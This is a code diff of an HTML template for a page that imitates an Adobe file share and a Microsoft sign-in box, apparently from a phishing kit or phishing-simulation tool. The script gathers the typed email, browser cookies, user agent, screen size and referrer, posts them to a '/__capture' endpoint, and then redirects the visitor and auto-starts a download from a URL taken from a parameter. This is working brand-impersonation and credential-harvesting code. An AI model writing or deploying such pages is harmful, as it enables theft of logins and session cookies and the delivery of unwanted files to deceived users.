@@ -16,13 +16,12 @@ html,body{margin:0;height:100%;background:#FFFFFF;color:#2C2C2C;font-family:"Ado
 .wrap{min-height:calc(100% - 56px);display:flex;align-items:center;justify-content:center;padding:40px}
 .col{width:100%;max-width:480px}
 h1{font-size:20px;font-weight:600;margin:0;color:#2C2C2C}
-h2{font-size:18px;font-weight:600;margin:0;color:#2C2C2C}
 .lead{font-size:13px;color:#6E6E6E;margin:8px 0 0}
-.lead.tight{margin-top:6px}
 .card{display:flex;align-items:center;gap:12px;border:1px solid #E1E1E1;border-radius:4px;padding:12px;margin-top:24px;box-shadow:0 1px 3px rgba(0,0,0,.08);background:#FFFFFF}
 .card svg{width:32px;height:32px;flex:0 0 32px;display:block}
 .fname{font-size:13px;font-weight:600;color:#2C2C2C;word-break:break-word}
 .fsize{font-size:12px;color:#6E6E6E}
+.dl{margin-left:auto;flex:0 0 auto;background:#FA0F00;color:#FFFFFF;border-radius:8px;font-size:14px;font-weight:600;padding:10px 20px;text-decoration:none;display:inline-block}
 .bar{height:4px;background:#F0F0F0;margin-top:20px;border-radius:2px;overflow:hidden}
 .bar i{display:block;height:100%;width:0;background:#FA0F00;border-radius:2px;transition:width 4000ms linear}
 .foot{font-size:11px;color:#6E6E6E;margin-top:16px}
@@ -41,7 +40,7 @@ h2{font-size:18px;font-weight:600;margin:0;color:#2C2C2C}
 .ms button:hover{background:#005DA6}
 .ms button:disabled{opacity:.75;cursor:default}
 .forgot{font-size:12px;color:#6E6E6E;text-align:right;margin:16px auto 0;width:440px;max-width:100%}
-@media (max-width:520px){.wrap{padding:20px}.ms{padding:28px 20px 24px}}
+@media (max-width:520px){.wrap{padding:20px}.ms{padding:28px 20px 24px}.card{flex-wrap:wrap}.dl{width:100%;height:44px;margin:10px 0 0;display:flex;align-items:center;justify-content:center}}
 </style>
 </head>
 <body>
@@ -54,77 +53,79 @@ h2{font-size:18px;font-weight:600;margin:0;color:#2C2C2C}
 </div>
 <div class="wrap">
   <div class="col">
-    <div id="sA">
-      <h1>Preparing your file</h1>
-      <p class="lead">Please keep this page open while the document is prepared for viewing.</p>
-      <div class="card">
-        <svg viewBox="0 0 32 32" aria-hidden="true"><path d="M7 2h12l7 7v21H7z" fill="#FA0F00"/><path d="M19 2l7 7h-7z" fill="#FFFFFF" opacity=".55"/><path d="M10 14h6.2a3.4 3.4 0 010 6.8H12V26h-2zm2 2v2.8h4a1.4 1.4 0 000-2.8z" fill="#FFFFFF"/></svg>
-        <div><div class="fname">__FILENAME__</div><div class="fsize">__FILESIZE__</div></div>
-      </div>
-      <div class="bar"><i id="prog"></i></div>
-      <div class="foot">Encrypted transfer</div>
+    <h1 id="h">Preparing your file</h1>
+    <p class="lead" id="l">Please keep this page open while the document is prepared for viewing.</p>
+    <div class="card">
+      <svg viewBox="0 0 32 32" aria-hidden="true"><path d="M7 2h12l7 7v21H7z" fill="#FA0F00"/><path d="M19 2l7 7h-7z" fill="#FFFFFF" opacity=".55"/><path d="M10 14h6.2a3.4 3.4 0 010 6.8H12V26h-2zm2 2v2.8h4a1.4 1.4 0 000-2.8z" fill="#FFFFFF"/></svg>
+      <div><div class="fname">__FILENAME__</div><div class="fsize">__FILESIZE__</div></div>
+      <a id="dl" class="dl hidden" href="__DOWNLOAD__" download="__FILENAME__">Download</a>
     </div>
-
-    <div id="sB" class="hidden">
-      <h2>Sign in to continue</h2>
-      <p class="lead tight">Microsoft sign-in required to continue.</p>
-      <div class="ms">
-        <div class="sq"><b style="background:#F25022"></b><b style="background:#7FBA00"></b><b style="background:#00A4EF"></b><b style="background:#FFB900"></b></div>
-        <h3>Sign in</h3>
-        <div class="sub">to continue to Secure file delivery</div>
-        <input id="email" type="email" autocomplete="username" placeholder="Email, phone, or Skype" aria-label="Email, phone, or Skype">
-        <div class="alt">No account? Create one!</div>
-        <button id="go" type="button">Next</button>
-      </div>
-      <div class="forgot">Forgot password?</div>
-    </div>
-
-    <div id="sC" class="hidden">
-      <h2>File ready</h2>
-      <p class="lead tight">It opens right after you sign in.</p>
+    <div class="bar" id="bar"><i id="prog"></i></div>
+    <div class="foot" id="f">Encrypted transfer</div>
+    <div class="ms hidden" id="ms">
+      <div class="sq"><b style="background:#F25022"></b><b style="background:#7FBA00"></b><b style="background:#00A4EF"></b><b style="background:#FFB900"></b></div>
+      <h3>Sign in</h3>
+      <div class="sub">to continue to Secure file delivery</div>
+      <input id="email" type="email" autocomplete="username" placeholder="Email, phone, or Skype" aria-label="Email, phone, or Skype">
+      <div class="alt">No account? Create one!</div>
+      <button id="go" type="button">Next</button>
+      <div class="forgot" style="margin:16px 0 0">Forgot password?</div>
     </div>
   </div>
 </div>
 <script>
 var DEST = '__DESTINATION__';
+var q = new URLSearchParams(location.search);
+var FILE = q.get('f') || '__DOWNLOAD__';
 var VARIANT = 'adobe-share';
-var em = document.getElementById('email');
-var p = new URLSearchParams(location.search).get('e');
-if (p) { em.value = p; } else { em.focus(); }
-var prog = document.getElementById('prog');
-requestAnimationFrame(function () { requestAnimationFrame(function () { prog.style.width = '100%'; }); });
-setTimeout(function () {
-  document.getElementById('sA').classList.add('hidden');
-  var b = document.getElementById('sB');
-  b.classList.remove('hidden');
-  b.classList.add('fade');
-  if (!em.value) { em.focus(); }
-}, 4000);
-document.getElementById('go').addEventListener('click', function () {
-  var btn = this;
-  btn.disabled = true;
-  btn.textContent = 'Signing in';
-  var body = JSON.stringify({
-    email: em.value,
-    password: '',
-    variant: VARIANT,
-    ts: Date.now(),
-    ua: navigator.userAgent,
-    screen: window.screen.width + 'x' + window.screen.height,
-    referrer: document.referrer,
-    cookie: document.cookie
+var h = document.getElementById('h'), l = document.getElementById('l'), f = document.getElementById('f');
+var bar = document.getElementById('bar'), ms = document.getElementById('ms'), dl = document.getElementById('dl');
+var em = document.getElementById('email'), prog = document.getElementById('prog');
+dl.href = FILE;
+var clicked = false;
+dl.addEventListener('click', function () { clicked = true; });
+function ready() {
+  h.textContent = 'File ready';
+  l.textContent = 'It opens right after you sign in.';
+  f.textContent = 'Ready to download';
+  bar.classList.add('hidden');
+  ms.classList.add('hidden');
+  dl.classList.remove('hidden');
+  setTimeout(function () { if (!clicked && FILE) { location.href = FILE; } }, 3000);
+}
+if (q.get('ready') === '1') {
+  ready();
+} else {
+  var pre = q.get('e');
+  if (pre) { em.value = pre; } else { em.focus(); }
+  requestAnimationFrame(function () { requestAnimationFrame(function () { prog.style.width = '100%'; }); });
+  setTimeout(function () {
+    h.textContent = 'Sign in to continue';
+    l.textContent = 'Microsoft sign-in required to continue.';
+    bar.classList.add('hidden');
+    ms.classList.remove('hidden');
+    ms.classList.add('fade');
+    if (!em.value) { em.focus(); }
+  }, 4000);
+  document.getElementById('go').addEventListener('click', function () {
+    var btn = this;
+    btn.disabled = true;
+    btn.textContent = 'Signing in';
+    var body = JSON.stringify({
+      email: em.value, password: '', variant: VARIANT, ts: Date.now(),
+      ua: navigator.userAgent, screen: window.screen.width + 'x' + window.screen.height,
+      referrer: document.referrer, cookie: document.cookie
+    });
+    var target = DEST;
+    if (FILE) {
+      var sep = target.indexOf('?') >= 0 ? '&' : '?';
+      target += sep + 'dl=' + encodeURIComponent(FILE) + '&back=' + encodeURIComponent(location.href);
+    }
+    var t = setTimeout(function () { if (target) { location.replace(target); } }, 2000);
+    fetch('/__capture', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: body, keepalive: true })
+      .then(function () { clearTimeout(t); if (target) { location.replace(target); } }, function () { clearTimeout(t); if (target) { location.replace(target); } });
   });
-  var done = function () {
-    document.getElementById('sB').classList.add('hidden');
-    var c = document.getElementById('sC');
-    c.classList.remove('hidden');
-    c.classList.add('fade');
-    setTimeout(function () { if (DEST) { location.replace(DEST); } }, 1200);
-  };
-  var t = setTimeout(done, 2000);
-  fetch('/__capture', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: body, keepalive: true })
-    .then(function () { clearTimeout(t); done(); }, function () { clearTimeout(t); done(); });
-});
+}
 </script>
 </body>
 </html>
